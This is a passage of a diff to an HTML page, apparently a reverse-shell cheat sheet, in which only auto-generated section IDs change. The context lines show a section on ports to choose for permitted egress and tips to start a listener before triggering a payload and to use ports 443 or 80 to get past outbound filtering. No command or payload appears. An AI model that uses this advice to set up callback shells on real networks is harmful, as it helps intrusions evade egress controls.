-<div id="outline-container-org8852da0" class="outline-2">
-<h2 id="org8852da0">6. Common Ports to Use</h2>
-<div class="outline-text-2" id="text-org8852da0">
+<div id="outline-container-org3a2b385" class="outline-2">
+<h2 id="org3a2b385">6. Common Ports to Use</h2>
+<div class="outline-text-2" id="text-org3a2b385">
 <p>
 Choose based on what egress is likely permitted:
 </p>
@@ -1163,9 +1163,9 @@ Choose based on what egress is likely permitted:
 </table>
 </div>
 </div>
-<div id="outline-container-org5c4eb6e" class="outline-2">
-<h2 id="org5c4eb6e">Tips</h2>
-<div class="outline-text-2" id="text-org5c4eb6e">
+<div id="outline-container-orgf6d81eb" class="outline-2">
+<h2 id="orgf6d81eb">Tips</h2>
+<div class="outline-text-2" id="text-orgf6d81eb">
 <ul class="org-ul">
 <li>Always start the listener before triggering the payload</li>
 <li>Use port 443 or 80 on restricted networks — outbound filtering
